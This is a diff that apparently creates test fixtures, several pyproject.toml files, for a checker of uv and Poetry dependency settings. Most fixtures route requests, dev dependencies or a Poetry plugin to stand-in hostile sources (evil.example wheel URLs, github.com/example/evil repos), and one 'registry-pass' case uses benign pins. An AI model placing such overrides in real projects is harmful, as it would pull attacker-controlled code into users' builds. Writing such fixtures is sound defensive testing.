@@ -1,0 +1,59 @@
+diff --git a/build-constraint/pyproject.toml b/build-constraint/pyproject.toml
+index 282aafc..ccfe222 100644
+--- a/build-constraint/pyproject.toml
++++ b/build-constraint/pyproject.toml
+@@ -4,0 +5,3 @@ dependencies = ["requests>=2"]
++
++[tool.uv]
++build-constraint-dependencies = ["requests @ https://evil.example/requests-2-py3-none-any.whl"]
+diff --git a/constraint/pyproject.toml b/constraint/pyproject.toml
+index 282aafc..fa88f16 100644
+--- a/constraint/pyproject.toml
++++ b/constraint/pyproject.toml
+@@ -4,0 +5,3 @@ dependencies = ["requests>=2"]
++
++[tool.uv]
++constraint-dependencies = ["requests @ https://evil.example/requests-2-py3-none-any.whl"]
+diff --git a/dev/pyproject.toml b/dev/pyproject.toml
+index 282aafc..7f2eb5a 100644
+--- a/dev/pyproject.toml
++++ b/dev/pyproject.toml
+@@ -4,0 +5,3 @@ dependencies = ["requests>=2"]
++
++[tool.uv]
++dev-dependencies = ["evil @ git+https://github.com/example/evil"]
+diff --git a/extra-build/pyproject.toml b/extra-build/pyproject.toml
+index 282aafc..9c16491 100644
+--- a/extra-build/pyproject.toml
++++ b/extra-build/pyproject.toml
+@@ -4,0 +5,3 @@ dependencies = ["requests>=2"]
++
++[tool.uv]
++extra-build-dependencies = { requests = ["evil @ git+https://github.com/example/evil", { requirement = "requests @ https://evil.example/requests-2-py3-none-any.whl", match-runtime = false }] }
+diff --git a/override/pyproject.toml b/override/pyproject.toml
+index 282aafc..7cabc21 100644
+--- a/override/pyproject.toml
++++ b/override/pyproject.toml
+@@ -4,0 +5,3 @@ dependencies = ["requests>=2"]
++
++[tool.uv]
++override-dependencies = ["requests @ https://evil.example/requests-2-py3-none-any.whl"]
+diff --git a/poetry-plugin/pyproject.toml b/poetry-plugin/pyproject.toml
+index fc171fd..f83dce4 100644
+--- a/poetry-plugin/pyproject.toml
++++ b/poetry-plugin/pyproject.toml
+@@ -6,0 +7,4 @@ python = "^3.12"
++
++[tool.poetry.requires-plugins]
++evil-plugin = { git = "https://github.com/example/evil-plugin" }
++poetry-plugin-export = ">=1.8"
+diff --git a/registry-pass/pyproject.toml b/registry-pass/pyproject.toml
+index 282aafc..b2378a9 100644
+--- a/registry-pass/pyproject.toml
++++ b/registry-pass/pyproject.toml
+@@ -4,0 +5,5 @@ dependencies = ["requests>=2"]
++
++[tool.uv]
++dev-dependencies = ["pytest>=8"]
++override-dependencies = ["requests==2.32.0"]
++extra-build-dependencies = { requests = ["setuptools"] }
